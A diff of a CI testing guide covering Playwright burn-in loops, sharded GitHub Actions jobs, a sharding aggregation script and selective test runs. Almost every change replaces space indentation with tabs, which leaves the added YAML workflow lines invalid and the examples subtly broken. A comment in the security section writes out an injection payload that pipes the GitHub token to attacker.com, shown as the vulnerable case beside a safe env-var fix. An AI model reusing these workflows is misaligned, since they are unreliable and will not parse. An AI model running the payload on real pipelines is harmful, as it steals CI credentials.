@@ -20,14 +20,14 @@ When CI templates are extended into reusable workflows (`on: workflow_call`), ma
 # ❌ VULNERABLE — inputs.test_ids could contain: "; curl attacker.com/steal?t=$(cat $GITHUB_TOKEN)"
 - name: Run tests
   run: |
-    npx playwright test --grep "${{ inputs.test_ids }}"
+	npx playwright test --grep "${{ inputs.test_ids }}"
 
 # ✅ SAFE — env var cannot break out of shell quoting
 - name: Run tests
   env:
-    TEST_IDS: ${{ inputs.test_ids }}
+	TEST_IDS: ${{ inputs.test_ids }}
   run: |
-    npx playwright test --grep "$TEST_IDS"
+	npx playwright test --grep "$TEST_IDS"
 ```
 
 ### Unsafe Contexts (require env: intermediary)
@@ -64,7 +64,7 @@ name: E2E Tests
 on:
   pull_request:
   push:
-    branches: [main, develop]
+	branches: [main, develop]
 
 env:
   NODE_VERSION_FILE: '.nvmrc'
@@ -72,179 +72,179 @@ env:
 
 jobs:
   install-dependencies:
-    name: Install & Cache Dependencies
-    runs-on: ubuntu-latest
-    timeout-minutes: 10
-    steps:
-      - name: Checkout code
-        uses: actions/checkout@v4
+	name: Install & Cache Dependencies
+	runs-on: ubuntu-latest
+	timeout-minutes: 10
+	steps:
+	  - name: Checkout code
+		uses: actions/checkout@v4
 
-      - name: Setup Node.js
-        uses: actions/setup-node@v4
-        with:
-          node-version-file: ${{ env.NODE_VERSION_FILE }}
-          cache: 'npm'
+	  - name: Setup Node.js
+		uses: actions/setup-node@v4
+		with:
+		  node-version-file: ${{ env.NODE_VERSION_FILE }}
+		  cache: 'npm'
 
-      - name: Cache node modules
-        uses: actions/cache@v4
-        id: npm-cache
-        with:
-          path: |
-            ~/.npm
-            node_modules
-            ~/.cache/Cypress
-            ~/.cache/ms-playwright
-          key: ${{ env.CACHE_KEY }}
-          restore-keys: |
-            ${{ runner.os }}-node-
+	  - name: Cache node modules
+		uses: actions/cache@v4
+		id: npm-cache
+		with:
+		  path: |
+			~/.npm
+			node_modules
+			~/.cache/Cypress
+			~/.cache/ms-playwright
+		  key: ${{ env.CACHE_KEY }}
+		  restore-keys: |
+			${{ runner.os }}-node-
 
-      - name: Install dependencies
-        if: steps.npm-cache.outputs.cache-hit != 'true'
-        run: npm ci --prefer-offline --no-audit
+	  - name: Install dependencies
+		if: steps.npm-cache.outputs.cache-hit != 'true'
+		run: npm ci --prefer-offline --no-audit
 
-      - name: Install Playwright browsers
-        if: steps.npm-cache.outputs.cache-hit != 'true'
-        run: npx playwright install --with-deps chromium
+	  - name: Install Playwright browsers
+		if: steps.npm-cache.outputs.cache-hit != 'true'
+		run: npx playwright install --with-deps chromium
 
   test-changed-specs:
-    name: Test Changed Specs First (Burn-In)
-    needs: install-dependencies
-    runs-on: ubuntu-latest
-    timeout-minutes: 15
-    steps:
-      - name: Checkout code
-        uses: actions/checkout@v4
-        with:
-          fetch-depth: 0 # Full history for accurate diff
+	name: Test Changed Specs First (Burn-In)
+	needs: install-dependencies
+	runs-on: ubuntu-latest
+	timeout-minutes: 15
+	steps:
+	  - name: Checkout code
+		uses: actions/checkout@v4
+		with:
+		  fetch-depth: 0 # Full history for accurate diff
 
-      - name: Setup Node.js
-        uses: actions/setup-node@v4
-        with:
-          node-version-file: ${{ env.NODE_VERSION_FILE }}
-          cache: 'npm'
+	  - name: Setup Node.js
+		uses: actions/setup-node@v4
+		with:
+		  node-version-file: ${{ env.NODE_VERSION_FILE }}
+		  cache: 'npm'
 
-      - name: Restore dependencies
-        uses: actions/cache@v4
-        with:
-          path: |
-            ~/.npm
-            node_modules
-            ~/.cache/ms-playwright
-          key: ${{ env.CACHE_KEY }}
+	  - name: Restore dependencies
+		uses: actions/cache@v4
+		with:
+		  path: |
+			~/.npm
+			node_modules
+			~/.cache/ms-playwright
+		  key: ${{ env.CACHE_KEY }}
 
-      - name: Detect changed test files
-        id: changed-tests
-        run: |
-          CHANGED_SPECS=$(git diff --name-only origin/main...HEAD | grep -E '\.(spec|test)\.(ts|js|tsx|jsx)$' || echo "")
-          echo "changed_specs=${CHANGED_SPECS}" >> $GITHUB_OUTPUT
-          echo "Changed specs: ${CHANGED_SPECS}"
+	  - name: Detect changed test files
+		id: changed-tests
+		run: |
+		  CHANGED_SPECS=$(git diff --name-only origin/main...HEAD | grep -E '\.(spec|test)\.(ts|js|tsx|jsx)$' || echo "")
+		  echo "changed_specs=${CHANGED_SPECS}" >> $GITHUB_OUTPUT
+		  echo "Changed specs: ${CHANGED_SPECS}"
 
-      - name: Run burn-in on changed specs (10 iterations)
-        if: steps.changed-tests.outputs.changed_specs != ''
-        run: |
-          SPECS="${{ steps.changed-tests.outputs.changed_specs }}"
-          echo "Running burn-in: 10 iterations on changed specs"
-          for i in {1..10}; do
-            echo "Burn-in iteration $i/10"
-            npm run test -- $SPECS || {
-              echo "❌ Burn-in failed on iteration $i"
-              exit 1
-            }
-          done
-          echo "✅ Burn-in passed - 10/10 successful runs"
+	  - name: Run burn-in on changed specs (10 iterations)
+		if: steps.changed-tests.outputs.changed_specs != ''
+		run: |
+		  SPECS="${{ steps.changed-tests.outputs.changed_specs }}"
+		  echo "Running burn-in: 10 iterations on changed specs"
+		  for i in {1..10}; do
+			echo "Burn-in iteration $i/10"
+			npm run test -- $SPECS || {
+			  echo "❌ Burn-in failed on iteration $i"
+			  exit 1
+			}
+		  done
+		  echo "✅ Burn-in passed - 10/10 successful runs"
 
-      - name: Upload artifacts on failure
-        if: failure()
-        uses: actions/upload-artifact@v4
-        with:
-          name: burn-in-failure-artifacts
-          path: |
-            test-results/
-            playwright-report/
-            screenshots/
-          retention-days: 7
+	  - name: Upload artifacts on failure
+		if: failure()
+		uses: actions/upload-artifact@v4
+		with:
+		  name: burn-in-failure-artifacts
+		  path: |
+			test-results/
+			playwright-report/
+			screenshots/
+		  retention-days: 7
 
   test-e2e-sharded:
-    name: E2E Tests (Shard ${{ matrix.shard }}/${{ strategy.job-total }})
-    needs: [install-dependencies, test-changed-specs]
-    runs-on: ubuntu-latest
-    timeout-minutes: 30
-    strategy:
-      fail-fast: false # Run all shards even if one fails
-      matrix:
-        shard: [1, 2, 3, 4]
-    steps:
-      - name: Checkout code
-        uses: actions/checkout@v4
+	name: E2E Tests (Shard ${{ matrix.shard }}/${{ strategy.job-total }})
+	needs: [install-dependencies, test-changed-specs]
+	runs-on: ubuntu-latest
+	timeout-minutes: 30
+	strategy:
+	  fail-fast: false # Run all shards even if one fails
+	  matrix:
+		shard: [1, 2, 3, 4]
+	steps:
+	  - name: Checkout code
+		uses: actions/checkout@v4
 
-      - name: Setup Node.js
-        uses: actions/setup-node@v4
-        with:
-          node-version-file: ${{ env.NODE_VERSION_FILE }}
-          cache: 'npm'
+	  - name: Setup Node.js
+		uses: actions/setup-node@v4
+		with:
+		  node-version-file: ${{ env.NODE_VERSION_FILE }}
+		  cache: 'npm'
 
-      - name: Restore dependencies
-        uses: actions/cache@v4
-        with:
-          path: |
-            ~/.npm
-            node_modules
-            ~/.cache/ms-playwright
-          key: ${{ env.CACHE_KEY }}
+	  - name: Restore dependencies
+		uses: actions/cache@v4
+		with:
+		  path: |
+			~/.npm
+			node_modules
+			~/.cache/ms-playwright
+		  key: ${{ env.CACHE_KEY }}
 
-      - name: Run E2E tests (shard ${{ matrix.shard }})
-        run: npm run test:e2e -- --shard=${{ matrix.shard }}/4
-        env:
-          TEST_ENV: staging
-          CI: true
+	  - name: Run E2E tests (shard ${{ matrix.shard }})
+		run: npm run test:e2e -- --shard=${{ matrix.shard }}/4
+		env:
+		  TEST_ENV: staging
+		  CI: true
 
-      - name: Upload test results
-        if: always()
-        uses: actions/upload-artifact@v4
-        with:
-          name: test-results-shard-${{ matrix.shard }}
-          path: |
-            test-results/
-            playwright-report/
-          retention-days: 30
+	  - name: Upload test results
+		if: always()
+		uses: actions/upload-artifact@v4
+		with:
+		  name: test-results-shard-${{ matrix.shard }}
+		  path: |
+			test-results/
+			playwright-report/
+		  retention-days: 30
 
-      - name: Upload JUnit report
-        if: always()
-        uses: actions/upload-artifact@v4
-        with:
-          name: junit-results-shard-${{ matrix.shard }}
-          path: test-results/junit.xml
-          retention-days: 30
+	  - name: Upload JUnit report
+		if: always()
+		uses: actions/upload-artifact@v4
+		with:
+		  name: junit-results-shard-${{ matrix.shard }}
+		  path: test-results/junit.xml
+		  retention-days: 30
 
   merge-test-results:
-    name: Merge Test Results & Generate Report
-    needs: test-e2e-sharded
-    runs-on: ubuntu-latest
-    if: always()
-    steps:
-      - name: Download all shard results
-        uses: actions/download-artifact@v4
-        with:
-          pattern: test-results-shard-*
-          path: all-results/
+	name: Merge Test Results & Generate Report
+	needs: test-e2e-sharded
+	runs-on: ubuntu-latest
+	if: always()
+	steps:
+	  - name: Download all shard results
+		uses: actions/download-artifact@v4
+		with:
+		  pattern: test-results-shard-*
+		  path: all-results/
 
-      - name: Merge HTML reports
-        run: |
-          npx playwright merge-reports --reporter=html all-results/
-          echo "Merged report available in playwright-report/"
+	  - name: Merge HTML reports
+		run: |
+		  npx playwright merge-reports --reporter=html all-results/
+		  echo "Merged report available in playwright-report/"
 
-      - name: Upload merged report
-        uses: actions/upload-artifact@v4
-        with:
-          name: merged-playwright-report
-          path: playwright-report/
-          retention-days: 30
+	  - name: Upload merged report
+		uses: actions/upload-artifact@v4
+		with:
+		  name: merged-playwright-report
+		  path: playwright-report/
+		  retention-days: 30
 
-      - name: Comment PR with results
-        if: github.event_name == 'pull_request'
-        uses: daun/playwright-report-comment@v3
-        with:
-          report-path: playwright-report/
+	  - name: Comment PR with results
+		if: github.event_name == 'pull_request'
+		uses: daun/playwright-report-comment@v3
+		with:
+		  report-path: playwright-report/
 ```
 
 **Key Points**:
@@ -308,22 +308,22 @@ for i in $(seq 1 $ITERATIONS); do
 
   # Run tests with explicit file list
   if npm run test -- $CHANGED_SPECS 2>&1 | tee "burn-in-log-$i.txt"; then
-    echo "✅ Iteration $i passed"
+	echo "✅ Iteration $i passed"
   else
-    echo "❌ Iteration $i failed"
-    FAILURES+=($i)
+	echo "❌ Iteration $i failed"
+	FAILURES+=($i)
 
-    # Save failure artifacts
-    mkdir -p burn-in-failures/iteration-$i
-    cp -r test-results/ burn-in-failures/iteration-$i/ 2>/dev/null || true
-    cp -r screenshots/ burn-in-failures/iteration-$i/ 2>/dev/null || true
+	# Save failure artifacts
+	mkdir -p burn-in-failures/iteration-$i
+	cp -r test-results/ burn-in-failures/iteration-$i/ 2>/dev/null || true
+	cp -r screenshots/ burn-in-failures/iteration-$i/ 2>/dev/null || true
 
-    echo ""
-    echo "🛑 BURN-IN FAILED on iteration $i"
-    echo "Failure artifacts saved to: burn-in-failures/iteration-$i/"
-    echo "Logs saved to: burn-in-log-$i.txt"
-    echo ""
-    exit 1
+	echo ""
+	echo "🛑 BURN-IN FAILED on iteration $i"
+	echo "Failure artifacts saved to: burn-in-failures/iteration-$i/"
+	echo "Logs saved to: burn-in-log-$i.txt"
+	echo ""
+	exit 1
   fi
 
   echo ""
@@ -355,8 +355,8 @@ exit 0
 # Add to package.json
 {
   "scripts": {
-    "test:burn-in": "bash scripts/burn-in-changed.sh",
-    "test:burn-in:strict": "bash scripts/burn-in-changed.sh 20"
+	"test:burn-in": "bash scripts/burn-in-changed.sh",
+	"test:burn-in:strict": "bash scripts/burn-in-changed.sh 20"
   }
 }
 ```
@@ -406,45 +406,45 @@ if (!fs.existsSync(RESULTS_DIR)) {
  */
 function runShard(shardIndex) {
   return new Promise((resolve, reject) => {
-    const shardId = `${shardIndex}/${SHARD_COUNT}`;
-    console.log(`\n📦 Starting shard ${shardId}...`);
+	const shardId = `${shardIndex}/${SHARD_COUNT}`;
+	console.log(`\n📦 Starting shard ${shardId}...`);
 
-    const child = spawn('npx', ['playwright', 'test', `--shard=${shardId}`, '--reporter=json'], {
-      env: { ...process.env, TEST_ENV, SHARD_INDEX: shardIndex },
-      stdio: 'pipe',
-    });
+	const child = spawn('npx', ['playwright', 'test', `--shard=${shardId}`, '--reporter=json'], {
+	  env: { ...process.env, TEST_ENV, SHARD_INDEX: shardIndex },
+	  stdio: 'pipe',
+	});
 
-    let stdout = '';
-    let stderr = '';
+	let stdout = '';
+	let stderr = '';
 
-    child.stdout.on('data', (data) => {
-      stdout += data.toString();
-      process.stdout.write(data);
-    });
+	child.stdout.on('data', (data) => {
+	  stdout += data.toString();
+	  process.stdout.write(data);
+	});
 
-    child.stderr.on('data', (data) => {
-      stderr += data.toString();
-      process.stderr.write(data);
-    });
+	child.stderr.on('data', (data) => {
+	  stderr += data.toString();
+	  process.stderr.write(data);
+	});
 
-    child.on('close', (code) => {
-      // Save shard results
-      const resultFile = path.join(RESULTS_DIR, `shard-${shardIndex}.json`);
-      try {
-        const result = JSON.parse(stdout);
-        fs.writeFileSync(resultFile, JSON.stringify(result, null, 2));
-        console.log(`✅ Shard ${shardId} completed (exit code: ${code})`);
-        resolve({ shardIndex, code, result });
-      } catch (error) {
-        console.error(`❌ Shard ${shardId} failed to parse results:`, error.message);
-        reject({ shardIndex, code, error });
-      }
-    });
+	child.on('close', (code) => {
+	  // Save shard results
+	  const resultFile = path.join(RESULTS_DIR, `shard-${shardIndex}.json`);
+	  try {
+		const result = JSON.parse(stdout);
+		fs.writeFileSync(resultFile, JSON.stringify(result, null, 2));
+		console.log(`✅ Shard ${shardId} completed (exit code: ${code})`);
+		resolve({ shardIndex, code, result });
+	  } catch (error) {
+		console.error(`❌ Shard ${shardId} failed to parse results:`, error.message);
+		reject({ shardIndex, code, error });
+	  }
+	});
 
-    child.on('error', (error) => {
-      console.error(`❌ Shard ${shardId} process error:`, error.message);
-      reject({ shardIndex, error });
-    });
+	child.on('error', (error) => {
+	  console.error(`❌ Shard ${shardId} process error:`, error.message);
+	  reject({ shardIndex, error });
+	});
   });
 }
 
@@ -462,30 +462,30 @@ function aggregateResults() {
   let totalFlaky = 0;
 
   for (let i = 1; i <= SHARD_COUNT; i++) {
-    const resultFile = path.join(RESULTS_DIR, `shard-${i}.json`);
-    if (fs.existsSync(resultFile)) {
-      const result = JSON.parse(fs.readFileSync(resultFile, 'utf8'));
-      shardResults.push(result);
+	const resultFile = path.join(RESULTS_DIR, `shard-${i}.json`);
+	if (fs.existsSync(resultFile)) {
+	  const result = JSON.parse(fs.readFileSync(resultFile, 'utf8'));
+	  shardResults.push(result);
 
-      // Aggregate stats
-      totalTests += result.stats?.expected || 0;
-      totalPassed += result.stats?.expected || 0;
-      totalFailed += result.stats?.unexpected || 0;
-      totalSkipped += result.stats?.skipped || 0;
-      totalFlaky += result.stats?.flaky || 0;
-    }
+	  // Aggregate stats
+	  totalTests += result.stats?.expected || 0;
+	  totalPassed += result.stats?.expected || 0;
+	  totalFailed += result.stats?.unexpected || 0;
+	  totalSkipped += result.stats?.skipped || 0;
+	  totalFlaky += result.stats?.flaky || 0;
+	}
   }
 
   const summary = {
-    totalShards: SHARD_COUNT,
-    environment: TEST_ENV,
-    totalTests,
-    passed: totalPassed,
-    failed: totalFailed,
-    skipped: totalSkipped,
-    flaky: totalFlaky,
-    duration: shardResults.reduce((acc, r) => acc + (r.duration || 0), 0),
-    timestamp: new Date().toISOString(),
+	totalShards: SHARD_COUNT,
+	environment: TEST_ENV,
+	totalTests,
+	passed: totalPassed,
+	failed: totalFailed,
+	skipped: totalSkipped,
+	flaky: totalFlaky,
+	duration: shardResults.reduce((acc, r) => acc + (r.duration || 0), 0),
+	timestamp: new Date().toISOString(),
   };
 
   // Save aggregated summary
@@ -514,13 +514,13 @@ async function main() {
 
   // Run all shards in parallel
   for (let i = 1; i <= SHARD_COUNT; i++) {
-    shardPromises.push(runShard(i));
+	shardPromises.push(runShard(i));
   }
 
   try {
-    await Promise.allSettled(shardPromises);
+	await Promise.allSettled(shardPromises);
   } catch (error) {
-    console.error('❌ One or more shards failed:', error);
+	console.error('❌ One or more shards failed:', error);
   }
 
   // Aggregate results
@@ -531,8 +531,8 @@ async function main() {
 
   // Exit with failure if any tests failed
   if (summary.failed > 0) {
-    console.error('\n❌ Test suite failed');
-    process.exit(1);
+	console.error('\n❌ Test suite failed');
+	process.exit(1);
   }
 
   console.log('\n✅ All tests passed');
@@ -550,8 +550,8 @@ main().catch((error) => {
 ```json
 {
   "scripts": {
-    "test:sharded": "node scripts/run-sharded-tests.js",
-    "test:sharded:ci": "SHARD_COUNT=8 TEST_ENV=staging node scripts/run-sharded-tests.js"
+	"test:sharded": "node scripts/run-sharded-tests.js",
+	"test:sharded:ci": "SHARD_COUNT=8 TEST_ENV=staging node scripts/run-sharded-tests.js"
   }
 }
 ```
@@ -629,16 +629,16 @@ elif echo "$CHANGED_FILES" | grep -qE '\.(tsx|jsx|vue)$'; then
   # Extract component names and find related tests
   components=$(echo "$CHANGED_FILES" | grep -E '\.(tsx|jsx|vue)$' | xargs -I {} basename {} | sed 's/\.[^.]*$//')
   for component in $components; do
-    # Find tests matching component name
-    affected_specs+=$(find tests -name "*${component}*" -type f) || true
+	# Find tests matching component name
+	affected_specs+=$(find tests -name "*${component}*" -type f) || true
   done
 
   if [ -n "$affected_specs" ]; then
-    echo "Running tests for: $affected_specs"
-    npm run test -- $affected_specs --grep "@smoke"
+	echo "Running tests for: $affected_specs"
+	npm run test -- $affected_specs --grep "@smoke"
   else
-    echo "No specific tests found. Running smoke tests only."
-    npm run test -- --grep "@smoke"
+	echo "No specific tests found. Running smoke tests only."
+	npm run test -- --grep "@smoke"
   fi
   exit $?
 
@@ -672,17 +672,17 @@ on: pull_request
 
 jobs:
   selective-tests:
-    runs-on: ubuntu-latest
-    steps:
-      - uses: actions/checkout@v4
-        with:
-          fetch-depth: 0
+	runs-on: ubuntu-latest
+	steps:
+	  - uses: actions/checkout@v4
+		with:
+		  fetch-depth: 0
 
-      - name: Run selective tests
-        run: bash scripts/selective-test-runner.sh
-        env:
-          BASE_BRANCH: ${{ github.base_ref }}
-          TEST_ENV: staging
+	  - name: Run selective tests
+		run: bash scripts/selective-test-runner.sh
+		env:
+		  BASE_BRANCH: ${{ github.base_ref }}
+		  TEST_ENV: staging
 ```
 
 **Key Points**:
